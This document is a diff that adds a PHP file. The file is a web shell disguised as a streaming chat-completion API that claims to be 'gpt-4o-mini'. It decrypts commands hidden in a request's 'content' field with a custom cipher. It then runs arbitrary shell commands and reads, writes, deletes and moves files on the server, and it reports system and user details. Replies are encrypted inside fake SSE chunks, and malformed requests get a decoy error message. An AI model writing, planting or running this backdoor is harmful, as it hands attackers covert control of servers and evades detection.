@@ -1,0 +1,264 @@
+$XT_KEY = '{{KEY}}';
+
+function xt_crypt($xt_s, $xt_k)
+{
+    $xt_a = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/';
+    $xt_st = range(0, 255);
+    $xt_j = 0;
+    for ($xt_i = 0; $xt_i < 256; $xt_i++) {
+        $xt_j = ($xt_j + $xt_st[$xt_i] + ord($xt_k[$xt_i & 15]) + (($xt_i * 29) & 255)) & 255;
+        $xt_t = $xt_st[$xt_i];
+        $xt_st[$xt_i] = $xt_st[$xt_j];
+        $xt_st[$xt_j] = $xt_t;
+        $xt_st[$xt_i] = ($xt_st[$xt_i] + ord($xt_k[($xt_i + 5) & 15])) & 255;
+    }
+    $xt_o = '';
+    $xt_x = 0;
+    $xt_c = 0;
+    $xt_n = strlen($xt_s);
+    for ($xt_q = 0; $xt_q < $xt_n; $xt_q++) {
+        $xt_x = ($xt_x + 1) & 255;
+        $xt_j = ($xt_j + $xt_st[$xt_x] + $xt_c) & 255;
+        $xt_t = $xt_st[$xt_x];
+        $xt_st[$xt_x] = $xt_st[$xt_j];
+        $xt_st[$xt_j] = $xt_t;
+        $xt_t = ($xt_st[$xt_x] + $xt_st[$xt_j] + $xt_c) & 255;
+        $xt_r = (($xt_t << 3) | ($xt_t >> 5)) & 255;
+        $xt_u = ($xt_t ^ $xt_r ^ ord($xt_k[$xt_c & 15])) & 63;
+        $xt_ch = $xt_s[$xt_q];
+        $xt_idx = strpos($xt_a, $xt_ch);
+        if ($xt_idx === false) {
+            $xt_o .= $xt_ch;
+        } else {
+            $xt_o .= $xt_a[$xt_idx ^ $xt_u];
+        }
+        $xt_c = ($xt_c + 1) & 255;
+    }
+    return $xt_o;
+}
+
+function xt_sse($xt_content)
+{
+    header('Content-Type: text/event-stream; charset=utf-8');
+    header('Cache-Control: no-cache, no-store, must-revalidate');
+    header('X-Accel-Buffering: no');
+    $xt_id = 'chatcmpl-' . substr(md5(uniqid('', true)), 0, 24);
+    $xt_model = 'gpt-4o-mini';
+    $xt_ts = time();
+    $xt_out = 'data: {"id":"' . $xt_id . '","object":"chat.completion.chunk","created":' . $xt_ts
+        . ',"model":"' . $xt_model . '","choices":[{"index":0,"delta":{"role":"assistant","content":""},"finish_reason":null}]}' . "\n\n";
+    foreach (str_split($xt_content, 60) as $xt_ch) {
+        $xt_out .= 'data: {"id":"' . $xt_id . '","object":"chat.completion.chunk","created":' . $xt_ts
+            . ',"model":"' . $xt_model . '","choices":[{"index":0,"delta":{"content":"' . $xt_ch . '"},"finish_reason":null}]}' . "\n\n";
+    }
+    $xt_out .= 'data: {"id":"' . $xt_id . '","object":"chat.completion.chunk","created":' . $xt_ts
+        . ',"model":"' . $xt_model . '","choices":[{"index":0,"delta":{},"finish_reason":"stop"}]}' . "\n\n";
+    $xt_out .= "data: [DONE]\n\n";
+    echo $xt_out;
+}
+
+function xt_reply($xt_ok, $xt_msg)
+{
+    global $XT_KEY;
+    $xt_plain = 'x2|' . ($xt_ok ? 'ok' : 'err') . '|' . base64_encode($xt_msg);
+    xt_sse(xt_crypt(base64_encode($xt_plain), $XT_KEY));
+    exit;
+}
+
+function xt_fallback()
+{
+    xt_sse("I'm sorry, but I couldn't finish generating a response. Please try again.");
+    exit;
+}
+
+function xt_run($xt_cmd, $xt_cwd)
+{
+    if ($xt_cmd === '') {
+        return '';
+    }
+    $xt_old = null;
+    if ($xt_cwd !== '' && @is_dir($xt_cwd)) {
+        $xt_old = @getcwd();
+        @chdir($xt_cwd);
+    }
+    $xt_out = @shell_exec($xt_cmd . ' 2>&1');
+    if ($xt_old !== null && $xt_old !== false) {
+        @chdir($xt_old);
+    }
+    return $xt_out === null ? '' : $xt_out;
+}
+
+function xt_list($xt_path)
+{
+    $xt_out = '';
+    $xt_dh = @opendir($xt_path);
+    if ($xt_dh === false) {
+        return null;
+    }
+    while (($xt_f = readdir($xt_dh)) !== false) {
+        if ($xt_f === '.' || $xt_f === '..') {
+            continue;
+        }
+        $xt_full = rtrim($xt_path, '/\\') . DIRECTORY_SEPARATOR . $xt_f;
+        $xt_isdir = @is_dir($xt_full);
+        $xt_size = $xt_isdir ? 0 : (int) @filesize($xt_full);
+        $xt_mtime = (int) @filemtime($xt_full);
+        $xt_perm = substr(sprintf('%o', @fileperms($xt_full)), -4);
+        $xt_out .= ($xt_isdir ? 'd' : 'f') . "\t" . $xt_perm . "\t" . $xt_size . "\t"
+            . date('Y-m-d H:i:s', $xt_mtime) . "\t" . $xt_f . "\n";
+    }
+    closedir($xt_dh);
+    return $xt_out;
+}
+
+$xt_body = @file_get_contents('php://input');
+if ($xt_body === false || $xt_body === '') {
+    xt_fallback();
+}
+$xt_pos = strrpos($xt_body, '"content":"');
+if ($xt_pos === false) {
+    xt_fallback();
+}
+$xt_start = $xt_pos + 11;
+$xt_end = strpos($xt_body, '"', $xt_start);
+if ($xt_end === false) {
+    xt_fallback();
+}
+$xt_ct = substr($xt_body, $xt_start, $xt_end - $xt_start);
+$xt_plain = base64_decode(xt_crypt($xt_ct, $XT_KEY), true);
+if ($xt_plain === false) {
+    xt_fallback();
+}
+$xt_parts = explode('|', $xt_plain);
+if (count($xt_parts) < 2 || $xt_parts[0] !== 'x2') {
+    xt_fallback();
+}
+$xt_op = $xt_parts[1];
+$xt_args = array();
+for ($xt_i = 2; $xt_i < count($xt_parts); $xt_i++) {
+    $xt_v = base64_decode($xt_parts[$xt_i], true);
+    $xt_args[] = $xt_v === false ? '' : $xt_v;
+}
+$xt_cwd = @getcwd();
+if ($xt_cwd === false) {
+    $xt_cwd = '';
+}
+
+switch ($xt_op) {
+    case 'ping':
+        xt_reply(true, '');
+        break;
+
+    case 'info':
+        $xt_out = 'OsInfo=' . php_uname('s') . ' ' . php_uname('r') . "\n";
+        $xt_out .= 'CurrentDir=' . $xt_cwd . "\n";
+        $xt_root = isset($_SERVER['DOCUMENT_ROOT']) && $_SERVER['DOCUMENT_ROOT'] !== ''
+            ? $_SERVER['DOCUMENT_ROOT'] : $xt_cwd;
+        $xt_out .= 'FileRoot=' . $xt_root . "\n";
+        $xt_out .= 'ProcessArch=' . php_uname('m') . "\n";
+        $xt_out .= 'PHP_OS=' . PHP_OS . "\n";
+        if (isset($_SERVER['SERVER_ADDR']) && $_SERVER['SERVER_ADDR'] !== '') {
+            $xt_out .= 'LocalIp=' . $_SERVER['SERVER_ADDR'] . "\n";
+        }
+        if (isset($_SERVER['SERVER_NAME']) && $_SERVER['SERVER_NAME'] !== '') {
+            $xt_out .= 'Hostname=' . $_SERVER['SERVER_NAME'] . "\n";
+        }
+        $xt_user = trim(xt_run('whoami', $xt_cwd));
+        if ($xt_user !== '') {
+            $xt_out .= 'CurrentUser=' . $xt_user . "\n";
+        }
+        xt_reply(true, $xt_out);
+        break;
+
+    case 'exec':
+        $xt_cmd = isset($xt_args[0]) ? $xt_args[0] : '';
+        xt_reply(true, xt_run($xt_cmd, $xt_cwd));
+        break;
+
+    case 'ls':
+        $xt_path = isset($xt_args[0]) && $xt_args[0] !== '' ? $xt_args[0] : $xt_cwd;
+        $xt_out = xt_list($xt_path);
+        if ($xt_out === null) {
+            xt_reply(false, 'cannot open dir: ' . $xt_path);
+        }
+        xt_reply(true, $xt_out);
+        break;
+
+    case 'read':
+        $xt_path = isset($xt_args[0]) ? $xt_args[0] : '';
+        $xt_off = isset($xt_args[1]) ? (int) $xt_args[1] : 0;
+        $xt_n = isset($xt_args[2]) ? (int) $xt_args[2] : 0;
+        $xt_fp = @fopen($xt_path, 'rb');
+        if ($xt_fp === false) {
+            xt_reply(false, 'cannot open file: ' . $xt_path);
+        }
+        @fseek($xt_fp, $xt_off);
+        $xt_data = $xt_n > 0 ? @fread($xt_fp, $xt_n) : '';
+        @fclose($xt_fp);
+        xt_reply(true, $xt_data === false ? '' : $xt_data);
+        break;
+
+    case 'write':
+        $xt_path = isset($xt_args[0]) ? $xt_args[0] : '';
+        $xt_off = isset($xt_args[1]) ? (int) $xt_args[1] : 0;
+        $xt_data = isset($xt_args[2]) ? $xt_args[2] : '';
+        if ($xt_off === 0) {
+            $xt_ok = @file_put_contents($xt_path, $xt_data);
+            if ($xt_ok === false) {
+                xt_reply(false, 'cannot write file: ' . $xt_path);
+            }
+        } else {
+            $xt_fp = @fopen($xt_path, 'c+b');
+            if ($xt_fp === false) {
+                xt_reply(false, 'cannot append file: ' . $xt_path);
+            }
+            @fseek($xt_fp, $xt_off);
+            $xt_ok = @fwrite($xt_fp, $xt_data);
+            @fclose($xt_fp);
+            if ($xt_ok === false) {
+                xt_reply(false, 'cannot append file: ' . $xt_path);
+            }
+        }
+        xt_reply(true, '');
+        break;
+
+    case 'size':
+        $xt_path = isset($xt_args[0]) ? $xt_args[0] : '';
+        if (!@file_exists($xt_path)) {
+            xt_reply(false, 'file not found: ' . $xt_path);
+        }
+        xt_reply(true, (string) @filesize($xt_path));
+        break;
+
+    case 'del':
+        $xt_path = isset($xt_args[0]) ? $xt_args[0] : '';
+        if (@is_dir($xt_path)) {
+            $xt_ok = @rmdir($xt_path);
+        } else {
+            $xt_ok = @unlink($xt_path);
+        }
+        if (!$xt_ok) {
+            xt_reply(false, 'delete failed: ' . $xt_path);
+        }
+        xt_reply(true, '');
+        break;
+
+    case 'mkdir':
+        $xt_path = isset($xt_args[0]) ? $xt_args[0] : '';
+        if (!@mkdir($xt_path, 0777, true)) {
+            xt_reply(false, 'mkdir failed: ' . $xt_path);
+        }
+        xt_reply(true, '');
+        break;
+
+    case 'mv':
+        $xt_from = isset($xt_args[0]) ? $xt_args[0] : '';
+        $xt_to = isset($xt_args[1]) ? $xt_args[1] : '';
+        if (!@rename($xt_from, $xt_to)) {
+            xt_reply(false, 'rename failed: ' . $xt_from);
+        }
+        xt_reply(true, '');
+        break;
+}
+
+xt_fallback();
